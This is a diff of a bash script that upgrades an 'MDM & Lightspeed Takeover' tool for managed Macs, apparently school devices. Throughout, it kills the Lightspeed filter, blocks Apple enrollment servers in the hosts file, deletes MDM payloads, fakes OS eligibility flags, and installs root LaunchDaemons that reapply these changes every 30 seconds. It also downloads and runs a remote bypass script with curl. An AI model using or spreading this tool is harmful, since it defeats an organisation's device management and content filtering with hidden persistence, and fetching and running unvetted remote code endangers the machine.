@@ -11,22 +11,23 @@ C_CYAN='\033[1;36m'
 C_WHITE='\033[1;37m'
 
 clear
-printf "${C_CYAN}=====================================================${C_RESET}\n"
-printf "${C_WHITE}   🚀 ULTIMATE MDM & LIGHTSPEED TAKEOVER (v11) 🚀    ${C_RESET}\n"
-printf "${C_CYAN}=====================================================${C_RESET}\n"
-printf "${C_GREEN}1) AUTO-NUKE (Kill Lightspeed, Strip Blocks, Bypass MDM)${C_RESET}\n"
-printf "${C_GREEN}2) CUSTOM STRIP (Advanced - manually pick payloads)${C_RESET}\n"
-printf "${C_GREEN}3) REMOVE IPHONE MIRRORING BLOCK (Patch System & MDM)${C_RESET}\n"
-printf "${C_RED}4) NUCLEAR OPTION (Erase ALL profiles)${C_RESET}\n"
-printf "${C_YELLOW}5) EXIT${C_RESET}\n"
-printf "${C_CYAN}=====================================================${C_RESET}\n"
+printf "${C_CYAN}======================================================${C_RESET}\n"
+printf "${C_WHITE}   🚀 ULTIMATE MDM & LIGHTSPEED TAKEOVER (v13) 🚀     ${C_RESET}\n"
+printf "${C_CYAN}======================================================${C_RESET}\n"
+printf "${C_GREEN}1) Stop and Exit${C_RESET}\n"
+printf "${C_GREEN}2) Bypass MDM + Kill Lightspeed${C_RESET}\n"
+printf "${C_GREEN}3) Bypass MDM + Kill Lightspeed + Remove iPhone Mirroring Block${C_RESET}\n"
+printf "${C_PURPLE}4) Bypass MDM + Kill Lightspeed + Custom Profile Remover (Advanced User Caution)${C_RESET}\n"
+printf "${C_RED}5) Erasure (Nuclear Option - removes all profiles)${C_RESET}\n"
+printf "${C_CYAN}======================================================${C_RESET}\n"
 
 read -p "$(printf "${C_WHITE}Select an option [1-5]: ${C_RESET}")" menu_choice
 
-if [ "$menu_choice" == "5" ]; then
+if [ "$menu_choice" == "1" ]; then
+    printf "${C_RED}Exiting...${C_RESET}\n"
     exit 0
-elif ! [[ "$menu_choice" =~ ^[1-4]$ ]]; then
-    printf "${C_RED}Invalid choice.${C_RESET}\n"
+elif ! [[ "$menu_choice" =~ ^[2-5]$ ]]; then
+    printf "${C_RED}Invalid choice. Exiting.${C_RESET}\n"
     exit 1
 fi
 
@@ -54,11 +55,11 @@ printf "${C_GREEN}✅ Data Volume: $DATA_VOL${C_RESET}\n"
 PROFILE_DIR="$DATA_VOL/private/var/db/ConfigurationProfiles"
 MDM_FILE=$(find "$PROFILE_DIR" -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
 
-# --- FORTRESS DEPLOYMENT (Runs for options 1, 2, and 3) ---
-if [[ "$menu_choice" == "1" || "$menu_choice" == "2" || "$menu_choice" == "3" ]]; then
-    printf "\n${C_BLUE}[*] Deploying Immortal Guardians...${C_RESET}\n"
+# --- FORTRESS DEPLOYMENT (Lightspeed Killer) ---
+# Deploy this for all options except the Nuclear erasure (Option 5)
+if [ "$menu_choice" != "5" ]; then
+    printf "\n${C_BLUE}[*] Deploying Lightspeed Guardians...${C_RESET}\n"
     
-    # 1. Lightspeed Killer
     cat << 'EOF' > "$DATA_VOL/private/var/root/kill-ls.sh"
 #!/bin/bash
 /usr/bin/pkill -9 lsfilter 2>/dev/null
@@ -88,75 +89,12 @@ EOF
 </dict>
 </plist>
 EOF
-
-    # 2. The Ultimate MDM/iPhone Mirroring Guardian (Runs constantly in the background)
-    cat << 'EOF' > "$DATA_VOL/private/var/root/guard-mdm.sh"
-#!/bin/bash
-
-# --- PART 1: Patch iPhone Mirroring System Eligibility ---
-ELIG_FILE=$(find /Volumes -name "eligibility.plist" -path "*os_eligibility*" 2>/dev/null | head -n 1)
-if [ -n "$ELIG_FILE" ]; then
-    chflags nouchg "$ELIG_FILE" 2>/dev/null
-    plutil -convert xml1 "$ELIG_FILE" 2>/dev/null
-    /usr/libexec/PlistBuddy -c "Add :AppleInternal bool true" "$ELIG_FILE" 2>/dev/null
-    /usr/libexec/PlistBuddy -c "Set :AppleInternal true" "$ELIG_FILE" 2>/dev/null
-    /usr/libexec/PlistBuddy -c "Add :DeviceRegion string US" "$ELIG_FILE" 2>/dev/null
-    /usr/libexec/PlistBuddy -c "Set :DeviceRegion US" "$ELIG_FILE" 2>/dev/null
-    chflags uchg "$ELIG_FILE" 2>/dev/null
+    printf "${C_GREEN}✅ Lightspeed Guardians Installed.${C_RESET}\n"
 fi
-
-# --- PART 2: Strip MDM Payloads ---
-FILE=$(find /Volumes -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
-if [ -n "$FILE" ]; then
-    TEMP="/private/var/root/temp_mdm.plist"
-    plutil -convert xml1 -o "$TEMP" "$FILE" 2>/dev/null
-    chflags nouchg "$FILE" 2>/dev/null
-    
-    j=0
-    DEL=()
-    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
-        DUMP=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" 2>/dev/null)
-        # Strip iPhone Block and Lightspeed
-        if echo "$DUMP" | grep -qiE "iphone|mirror|lightspeed|sophos"; then 
-            DEL+=($j)
-        fi
-        ((j++))
-    done
-    
-    if [ ${#DEL[@]} -gt 0 ]; then
-        sorted=($(for i in "${DEL[@]}"; do echo $i; done | sort -rn))
-        for idx in "${sorted[@]}"; do 
-            /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"
-        done
-        cp "$TEMP" "$FILE"
-        chflags uchg "$FILE" 2>/dev/null
-    fi
-    rm -f "$TEMP"
-fi
-EOF
-    chmod +x "$DATA_VOL/private/var/root/guard-mdm.sh"
-
-    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.guardmdm.plist"
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
-<plist version="1.0">
-<dict>
-    <key>Label</key><string>com.custom.guardmdm</string>
-    <key>ProgramArguments</key>
-    <array><string>/bin/bash</string><string>/private/var/root/guard-mdm.sh</string></array>
-    <key>RunAtLoad</key><true/>
-    <key>StartInterval</key><integer>30</integer>
-    <key>KeepAlive</key><true/>
-</dict>
-</plist>
-EOF
-    printf "${C_GREEN}✅ Guardians Installed (Active every 30s).${C_RESET}\n"
-fi
-
 
 # --- EXECUTE SPECIFIC OPTION LOGIC ---
-if [ "$menu_choice" == "1" ]; then
-    printf "\n${C_BLUE}[*] Blocking MDM Servers & Running Nuke...${C_RESET}\n"
+if [ "$menu_choice" == "2" ]; then
+    printf "\n${C_BLUE}[*] Running Auto-Nuke (MDM & Lightspeed)...${C_RESET}\n"
     HOSTS="$DATA_VOL/private/etc/hosts"
     if [ -f "$HOSTS" ]; then
         grep -v "deviceenrollment.apple.com" "$HOSTS" > "$HOSTS.tmp" 2>/dev/null && mv "$HOSTS.tmp" "$HOSTS"
@@ -165,11 +103,83 @@ if [ "$menu_choice" == "1" ]; then
         echo "0.0.0.0 iprofiles.apple.com" >> "$HOSTS"
         echo "0.0.0.0 relay.lsaccess.me" >> "$HOSTS"
     fi
-    bash "$DATA_VOL/private/var/root/guard-mdm.sh"
-    printf "${C_GREEN}✅ Auto-Nuke Complete.${C_RESET}\n"
+    printf "${C_GREEN}✅ MDM Servers Blocked.${C_RESET}\n"
 
-elif [ "$menu_choice" == "2" ]; then
-    printf "\n${C_PURPLE}[*] Scanning Payloads...${C_RESET}\n"
+elif [ "$menu_choice" == "3" ]; then
+    printf "\n${C_CYAN}[*] Removing iPhone Mirroring Block (System + MDM)...${C_RESET}\n"
+    
+    # 1. Patch the System Eligibility File (Bypasses Region Lock)
+    ELIG_FILE=$(find "$DATA_VOL" -name "eligibility.plist" -path "*os_eligibility*" 2>/dev/null | head -n 1)
+    if [ -n "$ELIG_FILE" ]; then
+        chflags nouchg "$ELIG_FILE" 2>/dev/null
+        plutil -convert xml1 "$ELIG_FILE" 2>/dev/null
+        /usr/libexec/PlistBuddy -c "Add :DeviceRegion string US" "$ELIG_FILE" 2>/dev/null
+        /usr/libexec/PlistBuddy -c "Set :DeviceRegion US" "$ELIG_FILE" 2>/dev/null
+        /usr/libexec/PlistBuddy -c "Add :AppleInternal bool true" "$ELIG_FILE" 2>/dev/null
+        /usr/libexec/PlistBuddy -c "Set :AppleInternal true" "$ELIG_FILE" 2>/dev/null
+        chflags uchg "$ELIG_FILE" 2>/dev/null
+        printf "${C_GREEN}✅ System Eligibility Patched to US.${C_RESET}\n"
+    fi
+
+    # 2. Clear the ScreenContinuity cache for the user
+    USER_PREF=$(find "$DATA_VOL/Users" -maxdepth 3 -name "com.apple.ScreenContinuity.plist" 2>/dev/null | head -n 1)
+    if [ -n "$USER_PREF" ]; then
+        rm -f "$USER_PREF"
+        printf "${C_GREEN}✅ Cleared iPhone Mirroring Cache.${C_RESET}\n"
+    fi
+
+    # 3. Create a Guardian specifically for iPhone Mirroring
+    cat << 'EOF' > "$DATA_VOL/private/var/root/guard-iphone.sh"
+#!/bin/bash
+# Keep patching eligibility
+ELIG_FILE=$(find /Volumes -name "eligibility.plist" -path "*os_eligibility*" 2>/dev/null | head -n 1)
+if [ -n "$ELIG_FILE" ]; then
+    chflags nouchg "$ELIG_FILE" 2>/dev/null
+    plutil -convert xml1 "$ELIG_FILE" 2>/dev/null
+    /usr/libexec/PlistBuddy -c "Set :DeviceRegion US" "$ELIG_FILE" 2>/dev/null
+    chflags uchg "$ELIG_FILE" 2>/dev/null
+fi
+
+# Strip MDM payload
+FILE=$(find /Volumes -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
+if [ -n "$FILE" ]; then
+    TEMP="/private/var/root/temp_mdm.plist"
+    plutil -convert xml1 -o "$TEMP" "$FILE" 2>/dev/null
+    chflags nouchg "$FILE" 2>/dev/null
+    j=0; DEL=()
+    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
+        if /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" 2>/dev/null | grep -qi "iphone\|mirror"; then DEL+=($j); fi
+        ((j++))
+    done
+    if [ ${#DEL[@]} -gt 0 ]; then
+        sorted=($(for i in "${DEL[@]}"; do echo $i; done | sort -rn))
+        for idx in "${sorted[@]}"; do /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"; done
+        cp "$TEMP" "$FILE"
+        chflags uchg "$FILE" 2>/dev/null
+    fi
+    rm -f "$TEMP"
+fi
+EOF
+    chmod +x "$DATA_VOL/private/var/root/guard-iphone.sh"
+
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.guardiphone.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key><string>com.custom.guardiphone</string>
+    <key>ProgramArguments</key>
+    <array><string>/bin/bash</string><string>/private/var/root/guard-iphone.sh</string></array>
+    <key>RunAtLoad</key><true/>
+    <key>StartInterval</key><integer>30</integer>
+</dict>
+</plist>
+EOF
+    bash "$DATA_VOL/private/var/root/guard-iphone.sh"
+    printf "${C_GREEN}✅ iPhone Mirroring Unblocked & Guardian Installed.${C_RESET}\n"
+
+elif [ "$menu_choice" == "4" ]; then
+    printf "\n${C_PURPLE}[*] Scanning Payloads for Custom Removal...${C_RESET}\n"
     TEMP="$DATA_VOL/private/var/root/temp_edit.plist"
     plutil -convert xml1 -o "$TEMP" "$MDM_FILE" 2>/dev/null
     chflags nouchg "$MDM_FILE" 2>/dev/null
@@ -208,14 +218,7 @@ elif [ "$menu_choice" == "2" ]; then
     fi
     rm -f "$TEMP"
 
-elif [ "$menu_choice" == "3" ]; then
-    printf "\n${C_CYAN}[*] Removing iPhone Mirroring Block (System + MDM)...${C_RESET}\n"
-    # The Guardians we installed above already contain the code to patch 
-    # the eligibility file and strip the MDM payload. We just run it manually once here.
-    bash "$DATA_VOL/private/var/root/guard-mdm.sh"
-    printf "${C_GREEN}✅ iPhone Mirroring eligibility patched and MDM payload removed.${C_RESET}\n"
-
-elif [ "$menu_choice" == "4" ]; then
+elif [ "$menu_choice" == "5" ]; then
     printf "\n${C_RED}[*] ☢️ ERASING ALL PROFILES...${C_RESET}\n"
     rm -rf "$PROFILE_DIR"
     mkdir -p "$PROFILE_DIR/Settings"
@@ -224,12 +227,14 @@ elif [ "$menu_choice" == "4" ]; then
 fi
 
 # --- FINAL STEP: ASSAFDORI BYPASS ---
-printf "\n${C_BLUE}[*] Launching MDM Bypass (Assafdori)...${C_RESET}\n"
-printf "${C_YELLOW}Press Enter on the prompts to use defaults (Apple / 1234).${C_RESET}\n\n"
-sleep 2
-curl -sL https://raw.githubusercontent.com/assafdori/bypass-mdm/main/bypass-mdm-v2.sh -o /tmp/bypass-mdm.sh
-chmod +x /tmp/bypass-mdm.sh
-/tmp/bypass-mdm.sh
+if [ "$menu_choice" != "5" ]; then
+    printf "\n${C_BLUE}[*] Launching MDM Bypass (Assafdori)...${C_RESET}\n"
+    printf "${C_YELLOW}Press Enter on the prompts to use defaults (Apple / 1234).${C_RESET}\n\n"
+    sleep 2
+    curl -sL https://raw.githubusercontent.com/assafdori/bypass-mdm/main/bypass-mdm-v2.sh -o /tmp/bypass-mdm.sh
+    chmod +x /tmp/bypass-mdm.sh
+    /tmp/bypass-mdm.sh
+fi
 
 printf "\n${C_CYAN}======================================================${C_RESET}\n"
 printf "${C_GREEN}🏆 SCRIPT COMPLETE. REBOOT YOUR MAC NOW.${C_RESET}\n"
